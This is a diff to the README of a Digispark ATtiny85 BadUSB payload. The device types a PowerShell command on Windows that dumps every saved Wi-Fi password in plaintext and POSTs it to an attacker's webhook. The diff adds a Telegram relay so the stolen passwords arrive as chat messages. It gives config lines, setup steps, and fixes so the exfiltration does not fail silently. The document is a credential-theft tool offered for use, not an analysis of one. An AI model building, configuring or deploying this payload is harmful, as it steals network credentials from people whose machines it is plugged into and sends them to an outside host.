@@ -1,9 +1,11 @@
 # Wi-Fi Password Grabber — Digispark ATtiny85 payload
 
 Payload that harvests every Wi-Fi profile saved on the machine, in plaintext, and POSTs the lot as
-JSON to a webhook you control.
+JSON to an endpoint you choose — a catch-all webhook, or a Telegram relay that lands it in a chat.
 
-Build footprint: 4442 bytes of flash (54.2% of the usable 6012) and 201 bytes of RAM (39.3% of 512).
+Build footprint: 4442 bytes of flash (54.2% of the usable 6012) and 201 bytes of RAM (39.3% of 512)
+with `VIA_TELEGRAM 0`; 4462 bytes (54.5%) in the Telegram build, RAM unchanged. The 20-byte difference
+is the longer URL in `PROGMEM`.
 
 Target : Windows 10 / 11 (developed and tested against Windows 11 26H2, build 26300)
 
@@ -73,18 +75,46 @@ until unplugged.
 
 ---
 
-## Set your webhook first
+## Choose the endpoint first
 
-`grabber.ino` ships with a placeholder URL that does **not** resolve:
+One switch decides where the capture goes. `grabber.ino` ships on `0`, whose URL is a placeholder that
+does **not** resolve — set a real one either way before flashing.
+
+### 0 — a catch-all webhook (default)
 
 ```c
+#define VIA_TELEGRAM 0
 #define WEBHOOK_URL "https://webhooktest.net/webhook/PASTE-YOUR-ID-HERE"
 ```
 
-Replace it before flashing, keep the double quotes. Any endpoint that accepts a JSON POST works,
-whatever it is powered by. Point it at a webhook with a viewing page and the capture is readable from a
-browser straight away; point it at a write-only endpoint and it needs another hop, but the payload is
-JSON, so it plugs into whatever you already run.
+Any endpoint that takes a JSON POST works: webhook.site, webhooktest.net, a request bin, your own
+listener. This is the shortest URL, so it is the smallest build, and the capture is readable straight
+off the endpoint's own page. Nothing is needed on the host side beyond accepting the POST.
+
+### 1 — a Telegram relay
+
+```c
+#define VIA_TELEGRAM 1
+#define WEBHOOK_URL "https://<host>/<BOT_TOKEN>/<CHAT_ID>"
+```
+
+Deploy `telegram-webhook/` from this repo and set `TELEGRAM_BOT_TOKEN` and `TELEGRAM_CHAT_ID` on the
+host, with both the bot token and the chat id also in the URL. The host forwards the POST to the chat,
+so the passwords arrive as a message with no dashboard to check.
+
+Two things about this build:
+
+- **The chat id goes in the path, not a form field.** A JSON POST has no form body for it to arrive in,
+  so a `chat_id` sent as `?chat_id=` or baked into the body is not where the payload can put it. The
+  route is `/<token>/<chat_id>`; `/` and `/token` fall back to `TELEGRAM_CHAT_ID`.
+- **`-Depth 3`** is added to `ConvertTo-Json` in this build so a nested `sharedKey` node cannot collapse
+  into `System.Object[]` text on the way to the chat.
+
+Get the chat id by messaging the bot once (`/start`) — a bot cannot open a conversation with a chat
+that has never spoken to it, and a wrong id looks identical to a working one from the device's side.
+
+If the host's config is wrong the capture is dropped in silence, which is the same as a closed lid for
+a blind run, so hit `GET /` first: it reports `token=set` / `chat=set` without printing either value.
 
 ## Verify it worked
 
@@ -99,6 +129,10 @@ one-element array, so check for either shape:
 ```
 
 Several profiles arrive as an array of those objects.
+
+On the Telegram build one POST becomes one chat message, one profile per line (`password: … | ssid: …`).
+A batch too long for a single message is split on profile boundaries across several, so a full profile
+list is not truncated by the 4096-character cap.
 
 `password: null` is expected for profiles without a PSK — open networks, and enterprise (`useOneX`)
 profiles, which keep their credentials in a separate cache that `netsh wlan export` does not touch.
@@ -128,9 +162,11 @@ heap here, so 39.3% is the floor rather than a peak.
 Those figures are the ones to build against. Anything that adds string handling, a `String`, or a
 second RAM-resident buffer will climb back toward the ceiling.
 
-The staged command is 405 characters, sent as raw HID keystrokes.
+The staged command is 405 characters on the default endpoint, sent as raw HID keystrokes; the Telegram
+build is longer by the URL difference.
 
-Case in the source is deliberate: `powershell`, `-nop`, `Post`, `ConvertTo-Json`, `ssid` and
+Case in the source is deliberate: `powershell`, `-nop`, `Post`, `ConvertTo-Json` / `ConvertTo-json`,
+`ssid` and
 `password` are each written the way they have to arrive.
 
 ---
